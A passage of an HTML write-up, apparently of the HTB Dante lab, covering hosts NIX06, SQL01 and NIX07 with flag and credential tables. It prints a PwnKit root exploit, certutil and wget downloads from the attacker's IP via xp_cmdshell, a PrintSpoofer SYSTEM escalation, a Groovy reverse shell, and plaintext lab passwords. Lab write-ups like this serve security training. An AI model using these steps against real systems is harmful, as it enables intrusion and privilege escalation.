+<h2 id="13-dante-admin-nix06-hashed-ssh-clue-and-sudo-group"><a href="#13-dante-admin-nix06-hashed-ssh-clue-and-sudo-group">13. DANTE-ADMIN-NIX06: hashed SSH clue and sudo group</a></h2>
+<p><strong>Target:</strong> <code>172.16.2.6</code>, Ubuntu 18.04. <strong>Flags:</strong> Julian user + root.</p>
+<h3 id="131-discovery-from-nix05--not-a-guessed-host"><a href="#131-discovery-from-nix05--not-a-guessed-host">13.1 Discovery from NIX05 — not a guessed host</a></h3>
+<p>NIX05 root access let us inspect <code>/home/julian/.ssh/known_hosts</code>; its stored hostname was hashed. In parallel, an ARP sweep found <code>172.16.2.6</code> in the same admin subnet, and an <code>ssh-keygen -F</code> check against the hashed known-hosts file positively matched <code>.6</code>.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># NIX05 root shell:</span>
+ip <span class="hljs-attr">-br</span> <span class="hljs-attr">-4</span> addr
+ip neigh show dev ens160
+<span class="hljs-keyword">for</span> n <span class="hljs-keyword">in</span> $(<span class="hljs-built_in">seq</span> 1 254); <span class="hljs-keyword">do</span>
+  ssh-keygen <span class="hljs-attr">-F</span> <span class="hljs-string">&quot;172.16.2.<span class="hljs-variable">$n</span>&quot;</span> <span class="hljs-attr">-f</span> /home/julian/.ssh/known_hosts 2&gt;/dev/null |
+    grep <span class="hljs-attr">-q</span> <span class="hljs-string">&#x27;found&#x27;</span> &amp;&amp; <span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;172.16.2.<span class="hljs-variable">$n</span>&quot;</span>
+<span class="hljs-keyword">done</span>
+ssh-keyscan <span class="hljs-attr">-t</span> ecdsa 172.16.2.6</code></pre></div>
+<p>NIX06 exposed TCP22, OpenSSH 7.6p1. Julian&#39;s known working password was also accepted there:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ssh <span class="hljs-attr">-o</span> UserKnownHostsFile=/home/julian/.ssh/known_hosts \
+  <span class="hljs-attr">-o</span> StrictHostKeyChecking=<span class="hljs-built_in">yes</span> julian@172.16.2.6
+<span class="hljs-comment"># Password: manchesterunited</span>
+hostname
+<span class="hljs-built_in">id</span></code></pre></div>
+<h3 id="132-user-flag"><a href="#132-user-flag">13.2 User flag</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cat</span> /home/julian/flag.txt</code></pre></div>
+<p><strong>User flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="133-initial-root-using-the-carried-over-pwnkit-build"><a href="#133-initial-root-using-the-carried-over-pwnkit-build">13.3 Initial root using the carried-over PwnKit build</a></h3>
+<p>NIX06&#39;s <code>policykit-1</code> was <code>0.105-20ubuntu0.18.04.5</code>, preceding the patched <code>.6</code> package. The host lacked GCC/make, so a binary compiled on NIX05 was transferred over SSH. The compiled program required only old compatible glibc symbols.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># NIX05: archive the already compiled PoC</span>
+<span class="hljs-built_in">cd</span> /tmp
+tar czf nix06-pwnkit.tar.gz <span class="hljs-attr">-C</span> /tmp dante-pwnkit
+scp nix06-pwnkit.tar.gz julian@172.16.2.6:/tmp/
+
+<span class="hljs-comment"># NIX06:</span>
+<span class="hljs-built_in">cd</span> /tmp
+tar xzf nix06-pwnkit.tar.gz
+<span class="hljs-built_in">cd</span> dante-pwnkit
+./cve-2021-4034
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">cat</span> /root/flag.txt</code></pre></div>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="134-verify-the-intended-credential-and-group-route"><a href="#134-verify-the-intended-credential-and-group-route">13.4 Verify the <em>intended</em> credential and group route</a></h3>
+<p>We then noticed another Linux account on NIX06:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>plongbottom:x:1000:1000:Paul,Longbottom,DANTE,DANTE,DANTE:/home/plongbottom:/bin/bash</code></pre></div>
+<p>Its group information:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=1000(plongbottom) gid=1000(plongbottom) groups=1000(plongbottom),27(sudo)</code></pre></div>
+<p>The old employee workbook contained <code>plongbottom:PowerfixSaturdayClub777</code>, and <strong>the password really worked on NIX06</strong>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>su - plongbottom
+<span class="hljs-comment"># Password: PowerfixSaturdayClub777</span>
+<span class="hljs-built_in">whoami</span>
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">sudo</span> <span class="hljs-attr">-l</span>
+<span class="hljs-built_in">sudo</span> <span class="hljs-attr">-i</span>
+<span class="hljs-built_in">whoami</span>
+<span class="hljs-built_in">cat</span> /root/flag.txt</code></pre></div>
+<p><code>sudo -l</code> allowed <code>(ALL : ALL) ALL</code>, and <code>sudo -i</code> gave real root UID 0. This independently demonstrated the group/credential route, even though PwnKit had already worked.</p>
+<p>The <code>plongbottom</code> <code>.ssh</code> directory was empty, and Paul&#39;s Desktop/Documents/Downloads contained no files in the enumeration. <strong>Julian&#39;s Desktop</strong>, not Paul&#39;s, provided our next crucial clue.</p>
+<hr>
+<h2 id="14-dante-sql01-leaked-sql-password-to-system"><a href="#14-dante-sql01-leaked-sql-password-to-system">14. DANTE-SQL01: leaked SQL password to SYSTEM</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.5</code>, Windows Server 2016 with SQL Server 2019 RTM Express. <strong>Flags:</strong> FTP, SQL-user, SYSTEM.</p>
+<h3 id="141-early-reconnaissance-and-ftp-flag"><a href="#141-early-reconnaissance-and-ftp-flag">14.1 Early reconnaissance and FTP flag</a></h3>
+<p>Early tests showed anonymous FTP with <code>/flag.txt</code>; the contents were the first flag found on SQL01:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>DANTE{REDACTED}</code></pre></div>
+<p>Later port checks confirmed SMB445 and SQL Server1433. SMBv1 was enabled, but MS17-010 was <strong>not</strong> positively confirmed. Anonymous SMB/RPC, NFS, blank <code>sa</code> password and reuse of unrelated Windows hashes did not provide an OS shell. <code>plongbottom</code>/<code>julian</code> credential tests later also failed.</p>
+<h3 id="142-password-note-on-nix06--actual-source"><a href="#142-password-note-on-nix06--actual-source">14.2 Password note on NIX06 — actual source</a></h3>
+<p>The breakthrough was on <strong>NIX06</strong>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>hostname
+<span class="hljs-built_in">ls</span> <span class="hljs-attr">-lah</span> /home/julian/Desktop/
+<span class="hljs-built_in">cat</span> /home/julian/Desktop/SQL</code></pre></div>
+<p>The file said James had reset Sophie&#39;s SQL password to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>TerrorInflictPurpleDirt996655</code></pre></div>
+<p>The original note explicitly advised Julian to ask Sophie to change it.</p>
+<h3 id="143-log-into-sql-server"><a href="#143-log-into-sql-server">14.3 Log into SQL Server</a></h3>
+<p>On Kali, route through the original internal Ligolo tunnel:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip route get 172.16.1.5
+nc <span class="hljs-attr">-nvz</span> <span class="hljs-attr">-w</span> 5 172.16.1.5 1433
+impacket-mssqlclient <span class="hljs-string">&#x27;sophie:TerrorInflictPurpleDirt996655@172.16.1.5&#x27;</span></code></pre></div>
+<p><strong>Do not use <code>-windows-auth</code> here.</strong> The actual successful login was SQL authentication. It connected to <code>DANTE-SQL01\SQLEXPRESS</code>:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">SELECT</span> <span class="hljs-built_in">SYSTEM_USER</span>;
+<span class="hljs-keyword">SELECT</span> IS_SRVROLEMEMBER(<span class="hljs-string">&#x27;sysadmin&#x27;</span>);
+<span class="hljs-keyword">EXEC</span> sp_configure <span class="hljs-string">&#x27;xp_cmdshell&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;whoami&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;whoami /priv&#x27;</span>;</code></pre></div>
+<p>Observed results:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>SYSTEM_USER = sophie
+IS_SRVROLEMEMBER('sysadmin') = 1
+xp_cmdshell = enabled
+whoami = nt service\mssql$sqlexpress
+SeImpersonatePrivilege = Enabled</code></pre></div>
+<p>SQL01 also contained <code>C:\DB_backups\db_backup.ps1</code>, with another, separately scoped Sophie credential <code>Alltheleavesarebrown1</code>; the note itself was not needed for the confirmed MSSQL login or privilege escalation.</p>
+<h3 id="144-use-printspoofer-with-seimpersonateprivilege"><a href="#144-use-printspoofer-with-seimpersonateprivilege">14.4 Use PrintSpoofer with SeImpersonatePrivilege</a></h3>
+<p>The spooler was running:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;sc query spooler&#x27;</span>;</code></pre></div>
+<p>We downloaded <code>PrintSpoofer64.exe</code> on Kali:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">mkdir</span> <span class="hljs-attr">-p</span> /tmp/dante-sql01
+<span class="hljs-built_in">cd</span> /tmp/dante-sql01
+wget <span class="hljs-attr">-O</span> PrintSpoofer64.exe \
+  https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe
+file PrintSpoofer64.exe
+python3 <span class="hljs-attr">-m</span> http.server 18081 <span class="hljs-attr">--bind</span> 10.10.16.53 <span class="hljs-attr">--directory</span> /tmp/dante-sql01</code></pre></div>
+<p>The <strong>server was started first</strong>, then the binary was fetched from the MSSQL context:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;certutil -urlcache -split -f http://10.10.16.53:18081/PrintSpoofer64.exe C:\Windows\Temp\PrintSpoofer64.exe&#x27;</span>;</code></pre></div>
+<p>The live HTTP log showed a GET arriving from the lab relay. PrintSpoofer then returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[+] Found privilege: SeImpersonatePrivilege
+[+] Named pipe listening...
+[+] CreateProcessAsUser() OK</code></pre></div>
+<p>But because the output was redirected to a SYSTEM-owned temp file, the SQL Server service account initially received <code>Access is denied</code>. This was an <strong>output ACL issue</strong>, not proof the exploit failed.</p>
+<h3 id="145-fix-output-acls-and-prove-system"><a href="#145-fix-output-acls-and-prove-system">14.5 Fix output ACLs and prove SYSTEM</a></h3>
+<p>We created the output file <em>first</em>, from the less-privileged service identity, in <code>C:\Users\Public</code>, and explicitly granted world-read permission:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;echo waiting &gt; C:\Users\Public\sql01-proof.txt&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;icacls C:\Users\Public\sql01-proof.txt /grant *S-1-1-0:R&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;C:\Windows\Temp\PrintSpoofer64.exe -c &quot;cmd.exe /c whoami &gt; C:\Users\Public\sql01-proof.txt&quot;&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;type C:\Users\Public\sql01-proof.txt&#x27;</span>;</code></pre></div>
+<p><strong>Observed output:</strong> <code>nt authority\system</code>.</p>
+<h3 id="146-find-and-read-both-sql01-flags"><a href="#146-find-and-read-both-sql01-flags">14.6 Find and read both SQL01 flags</a></h3>
+<p>The non-admin-readable file could be read directly:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;type C:\Users\flag.txt&#x27;</span>;</code></pre></div>
+<p><strong>SQL01 user flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>A SYSTEM-level search discovered <code>C:\Users\Administrator\Desktop\flag.txt</code> (as well as the first flag). To avoid the recursive <code>Application Data</code> junction loops and path-too-long messages found with <code>/s</code>, the path was used directly:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;echo waiting &gt; C:\Users\Public\sql01-result.txt&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;icacls C:\Users\Public\sql01-result.txt /grant *S-1-1-0:R&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;C:\Windows\Temp\PrintSpoofer64.exe -c &quot;cmd.exe /c type C:\Users\Administrator\Desktop\flag.txt &gt; C:\Users\Public\sql01-result.txt 2&gt;&amp;1&quot;&#x27;</span>;
+<span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">&#x27;type C:\Users\Public\sql01-result.txt&#x27;</span>;</code></pre></div>
+<p><strong>SQL01 SYSTEM flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>This completed SQL01 with <strong>three recorded flag strings</strong> across FTP and the host/user/SYSTEM access.</p>
+<hr>
+<h2 id="15-last-box-dante-nix07--jenkins"><a href="#15-last-box-dante-nix07--jenkins">15. Last box: DANTE-NIX07 / Jenkins</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.19</code>, hostname <code>DANTE-NIX07</code>. <strong>Flags:</strong> Jenkins job + root filesystem.</p>
+<h3 id="151-earlier-dead-end-jenkins-cli-disclosure"><a href="#151-earlier-dead-end-jenkins-cli-disclosure">15.1 Earlier dead end: Jenkins CLI disclosure</a></h3>
+<p>Jenkins <code>2.240</code> on TCP8080 required authentication for the script console. CVE-2024-23897&#39;s CLI <code>@file</code> behavior permitted limited disclosure of the beginning of selected files (<code>/etc/passwd</code>, some Jenkins XML), but not a usable credential. The encrypted secrets could not be reconstructed from anonymous output and signup was disabled. Blind passwords and generic login guesses were abandoned.</p>
+<h3 id="152-jenkins-administrator-password-recovered-from-dc02"><a href="#152-jenkins-administrator-password-recovered-from-dc02">15.2 Jenkins administrator password recovered from DC02</a></h3>
+<p>After fully compromising DC02, the relevant batch file was found on its Administrator desktop/document directory:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> <span class="hljs-literal">-LiteralPath</span> <span class="hljs-string">&#x27;C:\Users\Administrator\Documents\Jenkins.bat&#x27;</span></code></pre></div>
+<p>It contained the command:</p>
+<div class="code"><div class="bar"><span>bat</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">net</span> user Admin_129834765 SamsungOctober102030 /add</code></pre></div>
+<p>These were subsequently used to authenticate to Jenkins at:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>http://172.16.1.19:8080/login</code></pre></div>
+<p>The first flag was in a job called <strong><code>FLAG_HERE</code></strong>, specifically its description:</p>
+<p><strong>Jenkins job flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="153-groovy-script-console-to-the-jenkins-os-user"><a href="#153-groovy-script-console-to-the-jenkins-os-user">15.3 Groovy Script Console to the Jenkins OS user</a></h3>
+<p><code>Manage Jenkins → Script Console</code> (<code>/script</code>) allowed Groovy to launch local OS commands. The following is representative of the successfully used command execution:</p>
+<div class="code"><div class="bar"><span>groovy</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">def</span> cmds = [<span class="hljs-string">&quot;id&quot;</span>, <span class="hljs-string">&quot;hostname&quot;</span>, <span class="hljs-string">&quot;cat /etc/passwd&quot;</span>, <span class="hljs-string">&quot;lsblk&quot;</span>, <span class="hljs-string">&quot;cat /proc/mounts&quot;</span>]
+cmds.each { cmd -&gt;
+    println <span class="hljs-string">&quot;===== ${cmd} =====&quot;</span>
+    <span class="hljs-keyword">def</span> p = [<span class="hljs-string">&quot;bash&quot;</span>, <span class="hljs-string">&quot;-c&quot;</span>, cmd].execute()
+    p.waitFor()
+    println p.<span class="hljs-keyword">in</span>.text
+    println p.err.text
+}</code></pre></div>
+<p>The output confirmed:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=126(jenkins) gid=133(jenkins) groups=133(jenkins)
+DANTE-NIX07</code></pre></div>
+<p>It also revealed Linux users:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>lou:x:1000:1000:...:/home/lou:/bin/bash
+ian:x:1001:1001:...:/home/ian:/bin/bash</code></pre></div>
+<p><code>id lou</code> showed groups including <code>sudo</code> and <code>lxd</code>. <code>id ian</code> showed <strong>group <code>disk</code> (GID 6)</strong>. <code>/dev/sda5</code> was an ext4 mounted root partition with device permissions <code>brw-rw---- root disk</code>.</p>
+<p>This suggested a dependency: become <code>ian</code>, then read the root filesystem via the raw block device.</p>
+<h3 id="154-reverse-shell-pty-and-pspy"><a href="#154-reverse-shell-pty-and-pspy">15.4 Reverse shell, PTY and pspy</a></h3>
+<p>Kali listener:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>rlwrap nc <span class="hljs-attr">-lvnp</span> 9898</code></pre></div>
+<p>A Groovy TCP/Bash reverse-shell runner in the Script Console connected to the Kali VPN IP <code>10.10.16.53</code> at port 9898. The shell was verified as <code>jenkins@DANTE-NIX07</code> and then upgraded:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">whoami</span>
+hostname
+python3 <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></code></pre></div>
+<p>Static examination of <code>/etc/crontab</code> did not show the custom root invocation, so we transferred <code>pspy64</code> and observed processes as they started.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># Kali:</span>
+<span class="hljs-built_in">mkdir</span> <span class="hljs-attr">-p</span> /tmp/dante-nix07
+<span class="hljs-built_in">cd</span> /tmp/dante-nix07
+wget <span class="hljs-attr">-O</span> pspy64 https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64
+python3 <span class="hljs-attr">-m</span> http.server 18082 <span class="hljs-attr">--bind</span> 10.10.16.53 <span class="hljs-attr">--directory</span> /tmp/dante-nix07
+
+<span class="hljs-comment"># Jenkins shell:</span>
+<span class="hljs-built_in">cd</span> /tmp
+wget http://10.10.16.53:18082/pspy64 <span class="hljs-attr">-O</span> pspy64
+<span class="hljs-built_in">chmod</span> +x pspy64
+./pspy64 <span class="hljs-attr">-pf</span> <span class="hljs-attr">-i</span> 1000</code></pre></div>
+<p><strong>Actual <code>pspy</code> evidence (23 Oct UTC):</strong></p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>2026/10/23 18:35:01 CMD: UID=0 PID=12641 | /bin/sh -c /bin/bash mysql -u ian -p VPN123ZXC
+2026/10/23 18:35:01 CMD: UID=0 PID=12642 | /bin/bash mysql -u ian -p VPN123ZXC</code></pre></div>
+<p>The credential <strong>was independently observed in the user&#39;s live <code>pspy</code> output</strong>. It was not merely assumed from an external writeup. Its validity as a Linux login password was checked next.</p>
+<h3 id="155-switch-to-ian-and-exploit-disk-group-membership"><a href="#155-switch-to-ian-and-exploit-disk-group-membership">15.5 Switch to Ian and exploit disk-group membership</a></h3>
+<p>After stopping <code>pspy</code> with <code>Ctrl+C</code>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>su - ian
+<span class="hljs-comment"># Password: VPN123ZXC</span>
+<span class="hljs-built_in">whoami</span>
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">groups</span>
+<span class="hljs-built_in">ls</span> <span class="hljs-attr">-l</span> /dev/sda5
+<span class="hljs-built_in">command</span> <span class="hljs-attr">-v</span> debugfs</code></pre></div>
+<p>Confirmed:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ian
+uid=1001(ian) gid=1001(ian) groups=1001(ian),6(disk)
+brw-rw---- 1 root disk 8,5 ... /dev/sda5
+/usr/sbin/debugfs</code></pre></div>
+<p>Root&#39;s directory was not normally readable by Ian through ordinary path permissions. However, membership in <code>disk</code> allowed opening the underlying block device without ordinary VFS permission checks for <code>/root</code>.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>debugfs <span class="hljs-attr">-R</span> <span class="hljs-string">&#x27;ls -l /root&#x27;</span> /dev/sda5
+debugfs <span class="hljs-attr">-R</span> <span class="hljs-string">&#x27;cat /root/flag.txt&#x27;</span> /dev/sda5</code></pre></div>
+<p>The first command enumerated <code>/root</code> in the ext4 filesystem, and the second printed:</p>
+<p><strong>Final NIX07 flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p><strong>Important distinction:</strong> Ian obtained the <strong>root flag</strong>, but the final command did <strong>not</strong> change his process to <code>uid=0</code>. The primitive was raw block-device read access through <code>disk</code> group membership. We did not claim a root interactive shell where none was demonstrated.</p>
+<hr>
+<h2 id="16-full-recovered-flag-inventory"><a href="#16-full-recovered-flag-inventory">16. Full recovered flag inventory</a></h2>
+<p>The user&#39;s HTB dashboard result is <strong>27/27</strong>. The archived and current transcripts below explicitly retain <strong>26 fully specified flag strings</strong> plus one <code>robots.txt</code> flag-shaped candidate. The exact order here is <strong>documentation order</strong>, not a claim that this was the score submission sequence.</p>
+<div class="table" tabindex="0"><table><thead><tr><th>#</th><th>Host/source</th><th>Flag string</th><th>Evidence confidence</th></tr></thead><tbody><tr><td>1</td><td>WEB-NIX01 James</td><td><code>DANTE{REDACTED}</code></td><td>confirmed</td></tr><tr><td>2</td><td>WEB-NIX01 root</td><td><code>DANTE{REDACTED}</code></td><td>confirmed</td></tr><tr><td>3</td><td>NIX02 Margaret</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>4</td><td>NIX02 root</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>5</td><td>NIX03 Webmin</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>6</td><td>NIX04 AppGini SQLi</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>7</td><td>NIX04 Ben</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>8</td><td>NIX04 root</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>9</td><td>WS01 Gerald</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>10</td><td>WS01 SYSTEM</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>11</td><td>WS03 Blake</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>12</td><td>WS03 SYSTEM</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>13</td><td>DC01 Katwamba</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>14</td><td>DC01 <code>mrb3n</code> AD Info</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>15</td><td>SQL01 FTP</td><td><code>DANTE{REDACTED}</code></td><td>earlier checkpoint</td></tr><tr><td>16</td><td>WS02 user</td><td><code>DANTE{REDACTED}</code></td><td>Oct 23 completion record</td></tr><tr><td>17</td><td>WS02 privileged</td><td><code>DANTE{REDACTED}</code></td><td>Oct 23 completion record</td></tr><tr><td>18</td><td>DC02 jbercov</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>19</td><td>DC02 Administrator</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>20</td><td>ADMIN-NIX05 root</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>21</td><td>ADMIN-NIX06 Julian</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>22</td><td>ADMIN-NIX06 root</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>23</td><td>SQL01 SQL-user</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>24</td><td>SQL01 SYSTEM</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>25</td><td>NIX07 Jenkins job</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>26</td><td>NIX07 root filesystem</td><td><code>DANTE{REDACTED}</code></td><td>independently captured</td></tr><tr><td>—</td><td>WEB-NIX01 <code>robots.txt</code></td><td><code>DANTE{REDACTED}</code></td><td><strong>observed but scoreboard acceptance unverified</strong></td></tr></tbody></table></div>
+<p><strong>Case-preservation note:</strong> Flag values are redacted in this public copy.</p>
+<p><strong>Flag accounting note:</strong> The first “16/27” historical checkpoint names fifteen exact strings in its retained inventory. The remaining one from that old scoreboard snapshot is not unambiguously mapped in the source documents. We therefore list the <code>robots.txt</code> candidate separately rather than making up a 27th confirmed source. The user&#39;s final statement that all 27 were completed stands independently of this textual-evidence gap.</p>
+<hr>
+<h2 id="17-credentials-and-attack-dependencies"><a href="#17-credentials-and-attack-dependencies">17. Credentials and attack dependencies</a></h2>
+<p>The point of the exercise was chaining <em>evidence-derived</em> credentials across hosts, not spraying every password everywhere.</p>
+<div class="table" tabindex="0"><table><thead><tr><th>Credential</th><th>First proven source</th><th>Target where verified</th><th>Consequence</th></tr></thead><tbody><tr><td><code>james:Toyota</code></td><td>WEB-NIX01 WordPress login / later Linux <code>su</code></td><td>WEB-NIX01</td><td>WP admin, Linux user, pivot foothold</td></tr><tr><td><code>margaret:Welcome1!2@3#</code></td><td>NIX02 HTTP disclosure</td><td>NIX02 SSH</td><td>restricted user access</td></tr><tr><td><code>admin:Password6543</code></td><td>NIX03 SMB/forensic capture</td><td>NIX03 Webmin</td><td>Webmin root command execution</td></tr><tr><td><code>ben:Welcometomyblog</code></td><td>NIX04 blog hash cracking</td><td>NIX04 SSH</td><td>user and sudo escalation</td></tr><tr><td><code>admin:admin</code></td><td>WS01 forum</td><td>WS01 web app</td><td>authenticated PHP upload</td></tr><tr><td><code>gerald:SomeoneSaveMe98</code></td><td>WS01 LSA/autologon</td><td>WS01 credential artifact</td><td>not assumed reused elsewhere</td></tr><tr><td><code>DANTE\katwamba:DishonestSupermanDiablo5679</code></td><td>DC01 LSA</td><td>DC01 AD domain</td><td>domain account credential</td></tr><tr><td><code>DANTE\mrb3n:Welcome1</code></td><td>DC01 offline NTDS hash crack</td><td>DC01 domain</td><td>AD account context</td></tr><tr><td><code>jbercov:myspace7</code></td><td>DC02 AS-REP offline crack</td><td><code>DANTE.ADMIN</code> WinRM</td><td>user shell, replication ACL discovery</td></tr><tr><td>DC02 Administrator NT <code>4c827b...7f8</code></td><td>DC02 DCSync</td><td>DC02 Evil-WinRM</td><td>Domain Admin</td></tr><tr><td><code>julian:manchesterunited</code></td><td>NIX04 shadow hash/recovered plaintext</td><td>NIX05 and NIX06 SSH</td><td>admin-Linux access</td></tr><tr><td><code>plongbottom:PowerfixSaturdayClub777</code></td><td>DC01 employee workbook, verified on NIX06</td><td>NIX06 Linux <code>su</code></td><td>sudo root</td></tr><tr><td><code>sophie:TerrorInflictPurpleDirt996655</code></td><td>NIX06 <code>/home/julian/Desktop/SQL</code></td><td>SQL01 SQLEXPRESS</td><td>SQL sysadmin and xp_cmdshell</td></tr><tr><td><code>Admin_129834765:SamsungOctober102030</code></td><td>DC02 <code>Jenkins.bat</code></td><td>NIX07 Jenkins</td><td>Groovy Script Console</td></tr><tr><td><code>ian:VPN123ZXC</code></td><td>NIX07 <code>pspy</code> cron command</td><td>NIX07 Linux <code>su</code></td><td><code>disk</code> group raw read of root flag</td></tr></tbody></table></div>
+<h3 id="credentials-that-did-not-work-as-guessed-cross-host-logins"><a href="#credentials-that-did-not-work-as-guessed-cross-host-logins">Credentials that <strong>did not</strong> work as guessed cross-host logins</a></h3>
+<ul>
+<li><code>plongbottom</code> and <code>julian</code> failed SQL01 local SMB and/or SQL authentication checks before Sophie&#39;s specific note was found.</li>
+<li><code>plongbottom</code> with <code>-windows-auth</code> on MSSQL returned <strong>untrusted domain</strong>, not proof of a matching SQL Server login.</li>
+<li>WS01 and WS03 local Administrator NTLM hashes were rejected on WS02/SQL01.</li>
+<li>The employee backup was a <strong>historical</strong> list; <code>jbercov:4567Holiday1</code> was outdated on DC02, and <code>plongbottom</code> was not a valid SQL01 login in the checks.</li>
